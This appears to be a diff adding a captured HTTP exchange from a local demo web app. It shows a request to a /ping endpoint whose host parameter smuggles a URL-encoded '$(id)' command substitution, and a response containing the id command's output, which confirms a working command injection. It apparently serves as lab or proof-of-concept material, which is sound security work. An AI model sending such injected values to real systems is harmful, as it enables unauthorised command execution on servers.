@@ -1,0 +1,8 @@
+GET http://127.0.0.1:18080/ping?host=%24%28id%29
+Status: 200
+Server: exocomp-demo-webapp/1.0 Python/3.12.13
+Date: Mon, 14 Dec 2026 11:12:46 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 59
+
+uid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)
